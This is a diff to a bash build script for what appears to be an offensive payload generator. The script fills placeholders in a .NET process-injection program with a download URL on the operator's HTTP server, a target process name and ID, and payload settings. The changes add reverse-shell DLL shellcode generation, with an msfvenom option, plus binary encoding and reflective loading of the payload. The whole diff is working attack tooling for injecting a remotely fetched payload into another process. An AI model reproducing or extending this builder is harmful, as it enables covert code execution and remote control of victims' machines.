@@ -54,24 +54,27 @@ compile_injection() {
         sed -i -E 's/\{payload\}//g' $injection_src_dir/Program.cs
         sed -i -E 's/injector\.Inject\(payload\);//g' $injection_src_dir/Program.cs
     fi
-    local DownloadUrl="http://$http_ip:$http_port/$target_build_dir/$payload_name.dll"
-    local PayloadName=""
-    if [[ ! -z $payload_path ]]; then
-        PayloadName=$(escape_sed $payload_path)
-    fi
+    local payload_name=$payload_output
+    local InjectionDownloadUrl="http://$http_ip:$http_port/$payload_name"
     echo "Injection Method: $InjectionMethod"
     sed -i -E 's/\{InjectionMethod\}/'"$InjectionMethod"'/g' $injection_src_dir/Program.cs
     echo "Injection Process Name: $InjectionProcessName"
     sed -i -E 's/\{InjectionProcessName\}/'"$InjectionProcessName"'/g' $injection_src_dir/Program.cs
-    echo "Download URL: $DownloadUrl"
-    DownloadUrl=$(escape_sed "$DownloadUrl")
-    sed -i -E 's/\{DownloadUrl\}/'"$DownloadUrl"'/g' $injection_src_dir/Program.cs
-    echo "Payload Name: $PayloadName"
-    sed -i -E 's/\{PayloadName\}/'"$PayloadName"'/g' $injection_src_dir/Program.cs
-    echo "Payload Type: $payload_type"
-    local payload_type=$(escape_sed "$payload_type")
-    sed -i -E 's/\{PayloadType\}/'"$payload_type"'/g' $injection_src_dir/Program.cs
-    build_dotnet "$injection_src_dir"    
+    echo "Injection Process ID: $InjectionProcessId"
+    sed -i -E 's/\{InjectionProcessId\}/'"$InjectionProcessId"'/g' $injection_src_dir/Program.cs
+    echo "Download URL: $InjectionDownloadUrl"
+    InjectionDownloadUrl=$(escape_sed "$InjectionDownloadUrl")
+    sed -i -E 's/\{DownloadUrl\}/'"$InjectionDownloadUrl"'/g' $injection_src_dir/Program.cs
+    echo "Payload Type: $InjectionPayloadType"
+    local InjectionPayloadTypeLocal=$(escape_sed "$InjectionPayloadType")
+    sed -i -E 's/\{PayloadType\}/'"$InjectionPayloadTypeLocal"'/g' $injection_src_dir/Program.cs
+    local InjectionPayloadLoadPathLocal="$InjectionPayloadLoadPath"
+    InjectionPayloadLoadPathLocal=$(escape_sed "$InjectionPayloadLoadPathLocal")
+    sed -i -E 's/\{PayloadLoadPath\}/'"$InjectionPayloadLoadPathLocal"'/g' $injection_src_dir/Program.cs
+    local InjectionPayloadReflectionStringLocal="$InjectionPayloadReflectionString"
+    InjectionPayloadReflectionStringLocal=$(escape_sed "$InjectionPayloadReflectionStringLocal")
+    sed -i -E 's/\{PayloadReflectionString\}/'"$InjectionPayloadReflectionStringLocal"'/g' $injection_src_dir/Program.cs
+    build_dotnet "$injection_src_dir"
 }
 
 create_injection_payload_shellcode() {
@@ -91,6 +94,7 @@ create_injection_payload_dll() {
     if [[ $injection_payload_type == "msfvenom" ]]; then
         create_injection_payload_dll_msfvenom
     elif [[ $injection_payload_type == "custom" ]]; then
+        echo "Creating custom injection payload with file: $1"
         create_injection_payload_dll_custom "$1"
     else
         echo "Invalid injection payload type: $injection_payload_type"
@@ -99,16 +103,12 @@ create_injection_payload_dll() {
 }
 
 create_injection_payload_dll_msfvenom() {
-    prepare_msfvenom
-    local payload_format=dll
-    local payload_output="shellcode.dll"
-    if [[ -z $InjectionMethod ]]; then
-        InjectionMethod="DllInjection"
-    elif [[ $InjectionMethod != "DllInjection" ]]; then
-        echo "Invalid method inside DLL injection: $InjectionMethod. Valid option is: DllInjection"
-        return 1
-    fi
-    generate_msfvenom_payload
+    get_dll_shellcode_reverse_shell
+    echo "payload: $payload_output"
+    encode_binary "$payload_output"
+    echo "encoded payload: $encoded_payload_output"
+    payload_output="$encoded_payload_output"
+    local InjectionPayloadLoadPath="$RANDOM"
     compile_injection
 }
 
@@ -124,6 +124,9 @@ create_injection_payload_dll_custom() {
         echo "Did not provide payload output for custom DLL injection"
         return 1
     fi
+    local encoded_payload_output
+    encoded_payload_output=$(encode_binary "$dll_name")    
+    payload_output="$encoded_payload_output"
     compile_injection
 }
 
